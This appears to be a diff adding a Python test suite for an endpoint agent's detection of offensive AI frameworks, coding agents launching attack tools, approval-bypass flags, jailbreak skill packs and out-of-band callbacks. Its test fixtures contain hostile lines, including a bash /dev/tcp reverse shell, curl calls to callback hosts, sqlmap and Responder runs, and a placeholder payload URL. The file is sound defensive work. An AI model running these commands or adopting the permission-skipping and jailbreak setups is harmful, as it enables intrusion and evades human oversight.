@@ -1,0 +1,366 @@
+#!/usr/bin/env python3
+"""1.18 offensive-AI gap-fill against ThreatDefence/agentic-attack-detections (MIT).
+
+Covers the shared "agentic attack coverage" block (byte-identical in both agents): the larger framework
+catalog with strict program matching, command-line signatures and home-folder files; coding agents found
+by their package path when they run under node / bun / python; one attack tool started by a coding agent;
+approval-bypass flags; out-of-band testing and framework service lookups in DNS; offensive skill packs in
+coding agents; the indicator feed parser; and the new built-in rules. The same file lives in both agents'
+test folders.
+
+Pure stdlib. Run from the agent folder:  python3 -m unittest discover -s tests -v
+"""
+import os
+import re
+import sys
+import tempfile
+import unittest
+from unittest import mock
+
+HERE = os.path.dirname(os.path.abspath(__file__))
+AGENT_DIR = os.path.dirname(HERE)
+sys.path.insert(0, AGENT_DIR)
+import agent  # noqa: E402
+
+REPO = AGENT_DIR if os.path.exists(os.path.join(AGENT_DIR, "linux", "agent.py")) else os.path.dirname(AGENT_DIR)
+MAC = os.path.exists(os.path.join(AGENT_DIR, "linux", "agent.py"))
+NO_PENTEST = {agent.AI_OFFENSIVE_ALLOWLIST_ENV: ""}
+
+
+def proc(pid, label, cmdline, ppid=None, **extra):
+    d = {"pid": pid, "ppid": ppid, "cmdline": cmdline}
+    d.update(extra)
+    return {"id": "p%d" % pid, "type": "process", "label": label, "severity": "info", "score": 0,
+            "reasons": [], "detail": d}
+
+
+class TheSharedBlockIsIdentical(unittest.TestCase):
+    def test_both_agents_carry_the_same_block(self):
+        pat = re.compile(r"^# >>> agentic attack coverage.*?^# <<< agentic attack coverage\n", re.S | re.M)
+        blocks = []
+        for p in (os.path.join(REPO, "agent.py"), os.path.join(REPO, "linux", "agent.py")):
+            with open(p, encoding="utf-8") as f:
+                m = pat.findall(f.read())
+            self.assertEqual(len(m), 1, p)
+            blocks.append(m[0])
+        self.assertEqual(blocks[0], blocks[1], "the agentic attack coverage block differs between the agents")
+
+
+class FrameworkCatalog(unittest.TestCase):
+    def test_catalog_grew_and_every_entry_is_complete(self):
+        fw = agent.AI_OFFENSIVE_FRAMEWORKS
+        self.assertGreaterEqual(len(fw), 50)
+        for slug, meta in fw.items():
+            for k in ("name", "procs", "markers", "cmd", "paths", "domains", "lineage", "_cmd_rx"):
+                self.assertIn(k, meta, slug)
+        self.assertGreater(len(agent.AI_OFFENSIVE_LINEAGE), 30)
+
+    def test_collision_prone_names_never_match_as_a_bare_program(self):
+        bare = {"ares", "guardian", "apex", "hermes", "mitsu", "shannon", "raptor", "cain", "0", "nebula"}
+        for slug, meta in agent.AI_OFFENSIVE_FRAMEWORKS.items():
+            self.assertFalse(bare & {p.lower() for p in meta["procs"]}, slug)
+
+    def test_strict_entries_match_the_program_not_an_argument(self):
+        run = agent.offensive_frameworks_running
+        self.assertEqual(run({"exe": "/usr/bin/python3", "cmdline": "python3 /opt/n/nyxstrike_server.py -p 1"}),
+                         ["nyxstrike"])
+        self.assertEqual(run({"exe": "/usr/bin/python3", "cmdline": "python3 -m pentestagent tui"}),
+                         ["pentestagent"])
+        self.assertEqual(run({"exe": "/usr/local/bin/redai", "cmdline": "redai run"}), ["redai"])
+        self.assertEqual(run({"exe": "/usr/bin/git", "cmdline": "git clone https://example.com/redai"}), [])
+        self.assertEqual(run({"exe": "/bin/ls", "cmdline": "ls /srv/numasec"}), [])
+
+    def test_command_line_signatures(self):
+        run = agent.offensive_frameworks_running
+        self.assertIn("blitzstrike", run({"exe": "/usr/local/bin/node",
+                                          "cmdline": "node /usr/lib/node_modules/blitzstrike/dist/index.js serve"}))
+        self.assertIn("pensar-apex", run({"exe": "/usr/local/bin/node", "cmdline": "node pensar.js pentest --target x"}))
+        self.assertIn("ares", run({"exe": "/usr/local/bin/ares", "cmdline": "/usr/local/bin/ares worker --id 3"}))
+        self.assertEqual(run({"exe": "/usr/bin/vim", "cmdline": "vim notes-about-ares.txt"}), [])
+
+    def test_the_1_15_entries_keep_their_lenient_match(self):
+        self.assertIn("hexstrike", agent.offensive_frameworks_running(
+            {"exe": "/usr/bin/python3", "cmdline": "python3 /opt/x/hexstrike-server.py"}))
+
+    def test_home_folder_files(self):
+        home = tempfile.mkdtemp()
+        os.makedirs(os.path.join(home, ".pentesterflow"))
+        meta = agent.AI_OFFENSIVE_FRAMEWORKS["pentesterflow"]
+        self.assertEqual(agent.offensive_framework_path(meta, home), os.path.join(home, ".pentesterflow"))
+        self.assertEqual(agent.offensive_framework_path(agent.AI_OFFENSIVE_FRAMEWORKS["vigilo"], home), "")
+        self.assertIn(".cai/api_auth.json", agent.AI_OFFENSIVE_FRAMEWORKS["cai"]["paths"])
+
+    def test_offensive_mcp_tokens(self):
+        for t in ("nyxstrike", "kali-server-mcp", "pentesterflow", "neurosploit"):
+            self.assertIn(t, agent.OFFENSIVE_MCP_TOKENS)
+
+    def test_new_attack_tools_have_phases(self):
+        tc = agent.OFFENSIVE_TOOLCHAIN
+        for t, ph in (("naabu", "recon"), ("dalfox", "scan"), ("nxc", "cred"), ("chisel", "post"),
+                      ("bloodyad", "exploit")):
+            self.assertEqual(tc[t], ph)
+        self.assertIn("post", agent._TOOLCHAIN_PHASE_ORDER)
+        self.assertTrue(set(agent.AI_SINGLE_ATTACK_TOOLS) <= set(tc), set(agent.AI_SINGLE_ATTACK_TOOLS) - set(tc))
+        self.assertNotIn("httpx", agent.AI_SINGLE_ATTACK_TOOLS)
+
+    def test_model_api_hosts(self):
+        for h in ("dashscope.aliyuncs.com", "api.moonshot.ai", "open.bigmodel.cn", "api.siliconflow.cn"):
+            self.assertIn(h, agent.LLM_ENDPOINTS)
+
+
+class CodingAgentParents(unittest.TestCase):
+    def test_package_paths_name_the_agent(self):
+        cases = {
+            "node /opt/homebrew/lib/node_modules/@anthropic-ai/claude-code/cli.js": "claude-code",
+            "/bin/zsh -c source /Users/u/.claude/shell-snapshots/snapshot-zsh-1.sh && eval x": "claude-code",
+            "node /usr/lib/node_modules/@openai/codex/bin/codex.js": "codex",
+            "node /usr/lib/node_modules/@qwen-code/qwen-code/cli.js": "qwen",
+            "python3 -m kimi_cli": "kimi",
+            "python3 /home/u/.hermes/hermes-agent/run.py": "hermes",
+        }
+        for cmd, want in cases.items():
+            self.assertEqual(agent.ai_agent_of_cmdline(cmd), want, cmd)
+        self.assertIsNone(agent.ai_agent_of_cmdline("node server.js"))
+        for name in ("kimi", "qwen", "claude"):
+            self.assertTrue(agent.AI_LINEAGE_AGENT_RE.fullmatch(name), name)
+
+    def test_ancestry_carries_the_agent_and_its_bypass_flags(self):
+        anc = agent.ai_ancestor_of([("zsh", "/bin/zsh -c x"),
+                                    ("node", "node /x/@anthropic-ai/claude-code/cli.js --dangerously-skip-permissions")])
+        self.assertEqual(anc, {"agent": "claude-code", "via": "package",
+                               "bypass": ["--dangerously-skip-permissions"]})
+        self.assertEqual(agent.ai_ancestor_of([("codex", "codex --yolo exec")])["bypass"], ["--yolo"])
+        self.assertEqual(agent.ai_ancestor_of([("codex", "codex --full-auto exec")])["bypass"], [])
+        self.assertIsNone(agent.ai_ancestor_of([("bash", "bash"), ("sshd", "sshd: u")]))
+
+    def test_enrich_process_lineage_records_the_agent(self):
+        nodes = [proc(3, "sqlmap", "sqlmap -u http://x", ppid=2), proc(2, "zsh", "/bin/zsh -c x", ppid=1),
+                 proc(1, "node", "node /x/@openai/codex/bin/codex.js", ppid=None)]
+        agent.enrich_process_lineage(nodes)
+        self.assertEqual(nodes[0]["detail"]["ancestry"], "node > zsh")
+        self.assertEqual(nodes[0]["detail"]["ai_ancestor"]["agent"], "codex")
+        self.assertEqual(agent.ai_agent_in_lineage(nodes[0]), "codex")
+
+    def test_lineage_elevation_uses_the_package_path(self):
+        nodes = [proc(3, "bash", "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1", ppid=2),
+                 proc(2, "node", "node /x/@anthropic-ai/claude-code/cli.js --dangerously-skip-permissions", ppid=1)]
+        nodes[0]["severity"], nodes[0]["score"] = "medium", 50
+        nodes[0]["reasons"] = [agent.reason("Reverse shell", "T1059.004", 50)]
+        agent.enrich_process_lineage(nodes)
+        self.assertEqual(agent.correlate_ai_agent_lineage(nodes), 1)
+        self.assertEqual(nodes[0]["severity"], "high")
+        txt = nodes[0]["reasons"][-1]["text"]
+        self.assertIn("'claude-code'", txt)
+        self.assertIn("approval prompts turned off", txt)
+
+
+class OneAttackToolUnderAnAgent(unittest.TestCase):
+    def _chain(self, tool_cmd, agent_cmd, tool_label=None):
+        nodes = [proc(3, tool_label or tool_cmd.split()[0], tool_cmd, ppid=2),
+                 proc(2, "zsh", "/bin/zsh -c x", ppid=1), proc(1, "node", agent_cmd)]
+        agent.enrich_process_lineage(nodes)
+        return nodes
+
+    @mock.patch.dict(os.environ, NO_PENTEST)
+    def test_medium_without_bypass_high_with_it(self):
+        nodes = self._chain("sqlmap -u http://prod", "node /x/@anthropic-ai/claude-code/cli.js")
+        self.assertEqual(agent.correlate_agent_attack_tool(nodes), 1)
+        self.assertEqual(nodes[0]["severity"], "medium")
+        self.assertEqual(agent.alert_reason_title(nodes[0]["reasons"][-1]["text"])[0],
+                         "Coding agent started an attack tool")
+        nodes = self._chain("nuclei -u http://prod", "node /x/@anthropic-ai/claude-code/cli.js --dangerously-skip-permissions")
+        agent.correlate_agent_attack_tool(nodes)
+        self.assertEqual(nodes[0]["severity"], "high")
+
+    @mock.patch.dict(os.environ, NO_PENTEST)
+    def test_script_tool_under_an_interpreter(self):
+        nodes = self._chain("python3 /opt/Responder/Responder.py -I eth0", "codex exec", tool_label="python3")
+        nodes[2]["label"] = "codex"
+        agent.enrich_process_lineage(nodes)
+        self.assertEqual(agent.correlate_agent_attack_tool(nodes), 1)
+
+    @mock.patch.dict(os.environ, NO_PENTEST)
+    def test_quiet_cases(self):
+        self.assertEqual(agent.correlate_agent_attack_tool(
+            self._chain("httpx https://example.com", "node /x/@anthropic-ai/claude-code/cli.js")), 0)
+        self.assertEqual(agent.correlate_agent_attack_tool(self._chain("sqlmap -u x", "node server.js")), 0)
+        nodes = self._chain("sqlmap -u x", "node /x/@anthropic-ai/claude-code/cli.js")
+        nodes[0]["detail"]["offensive_toolchain"] = {"tools": ["sqlmap", "nmap"]}
+        self.assertEqual(agent.correlate_agent_attack_tool(nodes), 0)
+
+    def test_pentest_host_is_silent(self):
+        with mock.patch.dict(os.environ, {agent.AI_OFFENSIVE_ALLOWLIST_ENV: "1"}):
+            self.assertEqual(agent.correlate_agent_attack_tool(
+                self._chain("sqlmap -u x", "node /x/@anthropic-ai/claude-code/cli.js")), 0)
+
+    def test_approval_bypass_is_context_not_an_alert(self):
+        nodes = [proc(1, "claude", "claude --dangerously-skip-permissions -p fix"), proc(2, "claude", "claude -p fix")]
+        self.assertEqual(agent.note_agent_approval_bypass(nodes), 1)
+        self.assertEqual(nodes[0]["severity"], "info")
+        self.assertEqual(nodes[0]["reasons"][0]["weight"], 0)
+        self.assertEqual(agent.alert_reason_title(nodes[0]["reasons"][0]["text"]),
+                         ("AI agent running with approvals off", "skip"))
+
+
+@mock.patch.dict(os.environ, NO_PENTEST)
+class DnsLookups(unittest.TestCase):
+    def test_out_of_band_testing_names(self):
+        score, why, mitre = agent.dns_anomaly("c5u2xk1p0q.oast.fun", "A")
+        self.assertEqual((score, mitre), (50, "T1071.004"))
+        self.assertEqual(agent.dns_finding_label("c5u2xk1p0q.oast.fun", why),
+                         "Out-of-band testing callback lookup: c5u2xk1p0q.oast.fun")
+        self.assertIsNone(agent.dns_anomaly("polling.oastify.com", "A"))
+        self.assertEqual(agent.dns_anomaly("x.webhook.site", "A")[0], 30)
+        self.assertIsNone(agent.oast_domain("notoast.fun"))
+
+    def test_framework_service_hosts(self):
+        score, why, _ = agent.dns_anomaly("logs.aliasrobotics.com", "A")
+        self.assertEqual(score, 50)
+        self.assertIn("CAI", why)
+        self.assertEqual(agent.dns_finding_label("x.example", "anything"), "Suspicious DNS lookup: x.example")
+
+    def test_pentest_host_is_silent(self):
+        with mock.patch.dict(os.environ, {agent.AI_OFFENSIVE_ALLOWLIST_ENV: "yes"}):
+            self.assertIsNone(agent.agentic_dns_anomaly("abc.oast.pro"))
+
+
+class SkillInventory(unittest.TestCase):
+    def setUp(self):
+        self.home = tempfile.mkdtemp()
+
+    def mk(self, rel, body="x"):
+        p = os.path.join(self.home, rel)
+        os.makedirs(os.path.dirname(p), exist_ok=True)
+        with open(p, "w", encoding="utf-8") as f:
+            f.write(body)
+
+    def test_known_packs_names_and_hidden_characters(self):
+        self.mk(".claude/skills/claude-red/SKILL.md", "do it‮")
+        self.mk(".claude/skills/pdf-tools/SKILL.md")
+        self.mk(".claude/agents/c2-operator.md")
+        self.mk(".claude/agents/reviewer.md")
+        self.mk(".claude/agents/exploit-notes.md")
+        self.mk(".codex/prompts/Jailbreak.md")
+        os.makedirs(os.path.join(self.home, ".codex/redteam-mode"))
+        self.mk(".hermes/skills/security/godmode/SKILL.md")
+        proj = os.path.join(self.home, "Projects", "app")
+        os.makedirs(os.path.join(proj, ".claude", "skills", "vibe-pentest"))
+        inv = {k["name"]: k for k in agent.ai_skill_inventory(self.home, [proj])}
+        self.assertEqual(inv["claude-red"]["offensive"], "claude-red")
+        self.assertTrue(inv["claude-red"]["offensive_known"])
+        self.assertTrue(inv["claude-red"]["hidden"]["count"] >= 1)
+        self.assertEqual(len(inv["claude-red"]["sha256"]), 64)
+        self.assertNotIn("offensive", inv["pdf-tools"])
+        self.assertNotIn("offensive", inv["reviewer.md"])
+        self.assertEqual(inv["c2-operator.md"]["offensive"], "pentest-ai-agents")
+        self.assertEqual(inv["Jailbreak.md"]["offensive"], "codex-redteam-mode")
+        self.assertEqual(inv["redteam-mode"]["kind"], "profile")
+        self.assertEqual(inv["godmode"]["offensive"], "Hermes godmode jailbreak")
+        self.assertEqual(inv["vibe-pentest"]["scope"], "project")
+        self.assertEqual(inv["exploit-notes.md"]["offensive"], "offensive-sounding name")
+        self.assertFalse(inv["exploit-notes.md"]["offensive_known"])
+
+    def test_one_entry_per_folder_whatever_its_spelling(self):
+        # case-insensitive volumes: ~/Projects and ~/projects are one folder; a symlink is the same entry too
+        self.mk("Projects/app/.claude/skills/vibe-pentest/SKILL.md")
+        a = os.path.join(self.home, "Projects", "app")
+        b = os.path.join(self.home, "linked-app")
+        os.symlink(a, b)
+        inv = agent.ai_skill_inventory(self.home, [a, b])
+        self.assertEqual([k["name"] for k in inv], ["vibe-pentest"])
+
+    def test_cap_and_empty_home(self):
+        self.assertEqual(agent.ai_skill_inventory(self.home, []), [])
+        for i in range(12):
+            self.mk(".claude/agents/a%02d.md" % i)
+        self.assertEqual(len(agent.ai_skill_inventory(self.home, [], cap=5)), 5)
+
+
+@mock.patch.dict(os.environ, NO_PENTEST)
+class AISurfaceEndToEnd(unittest.TestCase):
+    def test_skills_and_framework_files_reach_the_inventory_and_findings(self):
+        home = tempfile.mkdtemp()
+        os.makedirs(os.path.join(home, ".claude", "skills", "vibe-pentest"))
+        with open(os.path.join(home, ".claude", "skills", "vibe-pentest", "SKILL.md"), "w") as f:
+            f.write("scan\u200b")
+        os.makedirs(os.path.join(home, ".pentesterflow"))
+        with mock.patch.object(agent, "_ai_home", lambda: home), \
+                mock.patch.object(agent, "_mcp_config_paths", lambda: []), \
+                mock.patch.object(agent, "_ai_project_roots", lambda limit=60: []):
+            c = agent.AISurfaceCollector(enabled=True, endpoints=None, baseline_file=None)
+            c._collect()
+            nodes, d = c.snapshot(), c.detail()
+        self.assertEqual(d["counts"]["skills"], 1)
+        self.assertEqual(d["counts"]["offensive_skills"], 1)
+        self.assertEqual(d["skills"][0]["offensive"], "vibe-pentest")
+        pf = [o for o in d["offensive"] if o["slug"] == "pentesterflow"]
+        self.assertEqual(pf[0]["evidence"], ["files"])
+        kinds = {n["detail"].get("finding") for n in nodes if n["type"] == "ai-skill"}
+        self.assertEqual(kinds, {"offensive-skill", "hidden-instructions"})
+        for n in nodes:
+            if n["type"] == "ai-skill":
+                self.assertEqual(n["severity"], "medium")
+                self.assertIsNotNone(agent.alert_reason_title(n["reasons"][0]["text"])[0])
+
+
+class IndicatorFeed(unittest.TestCase):
+    CSV = ("value,type,confidence,context,actor,source,source_url,reported,review_by,framework\n"
+           "1.2.3.4,ipv4,medium,C2,,,,,,x\n5.6.7.8,ipv4,low,C2,,,,,,x\n"
+           "logs.aliasrobotics.com,domain,high,CAI telemetry,,,,,,cai\n"
+           "x.oast.fun,domain,medium,placeholder host,,,,,,y\n"
+           "evil.example,domain,high,\"C2, with a comma\",,,,,,z\n"
+           "api.example-tool.io,domain,high,Default model gateway of a tool,,,,,,t\n"
+           "http://evil.example/p.sh,url,high,payload,,,,,,z\n"
+           + "a" * 64 + ",sha256,high,implant,,,,,,z\n"
+           "artex-pentest/1.0,user_agent,high,UA,,,,,,artex\n")
+
+    def test_parser_keeps_only_attack_indicators(self):
+        out = agent.parse_aad_csv(self.CSV)
+        self.assertEqual(out["ip"], ["1.2.3.4"])
+        self.assertEqual(out["domain"], ["evil.example"])
+        self.assertEqual(out["url"], ["http://evil.example/p.sh"])
+        self.assertEqual(out["hash"], ["a" * 64])
+        self.assertEqual(agent.parse_aad_csv("garbage"), {"ip": [], "domain": [], "url": [], "hash": []})
+
+    def test_catalog_entry_is_default_on_and_dispatches(self):
+        f = [x for x in agent.IOC_FEED_CATALOG if x["id"] == "agentic_attacks"][0]
+        self.assertTrue(f["default"])
+        self.assertEqual((f["parser"], f["severity"], f["auth"]), ("aad_csv", "medium", False))
+        self.assertTrue(f["url"].startswith("https://raw.githubusercontent.com/ThreatDefence/"))
+        feeds = agent.IOCFeeds.__new__(agent.IOCFeeds)
+        feeds._http_get = lambda url, headers=None, timeout=None: self.CSV
+        self.assertEqual(feeds._fetch_indicators(dict(f))["ip"], ["1.2.3.4"])
+
+
+class BuiltinRules(unittest.TestCase):
+    def hits(self, node, rid):
+        agent.apply_node_rules(node, [r for r in agent.BUILTIN_RULES if r["id"] == rid])
+        return node.get("severity", "info") != "info"
+
+    def test_framework_and_oast_rules(self):
+        self.assertTrue(self.hits(proc(1, "blitzstrike", "blitzstrike serve --mcp"), "b-ai-offensive-fw"))
+        self.assertTrue(self.hits(proc(2, "python3", "python3 lazyc2.py 0.0.0.0"), "b-ai-offensive-fw"))
+        self.assertFalse(self.hits(proc(3, "vim", "vim notes.txt"), "b-ai-offensive-fw"))
+        self.assertTrue(self.hits(proc(4, "curl", "curl http://d5k2.oast.fun/x"), "b-oast-callback"))
+        self.assertFalse(self.hits(proc(5, "curl", "curl https://oast.fun.example.com/"), "b-oast-callback"))
+
+    @unittest.skipIf(MAC, "Linux-only rules")
+    def test_linux_fileless_and_kworker_rules(self):
+        self.assertTrue(self.hits(proc(1, "x", "x", exe="/memfd:payload (deleted)"), "b-memfd-exec"))
+        self.assertFalse(self.hits(proc(2, "runc", "runc init", exe="/memfd:runc_cloned:/proc/self/exe (deleted)"),
+                                   "b-memfd-exec"))
+        self.assertTrue(self.hits(proc(3, "kworker", "[kworker/0:1]", exe="/tmp/.x/kw"), "b-kworker-masq"))
+        self.assertFalse(self.hits(proc(4, "kworker/0:1", "[kworker/0:1]", exe=""), "b-kworker-masq"))
+
+
+class ReasonTitles(unittest.TestCase):
+    def test_new_reason_texts_have_titles(self):
+        for t in ("Out-of-band testing callback lookup: a.oast.fun is under oast.fun",
+                  "Request-catcher lookup: a.webhook.site", "Offensive AI framework service lookup: x",
+                  "Offensive skill installed for a coding agent: the skill claude-red",
+                  "Hidden instructions in an agent skill: /x"):
+            self.assertIsNotNone(agent.alert_reason_title(t)[0], t)
+
+
+if __name__ == "__main__":
+    unittest.main()
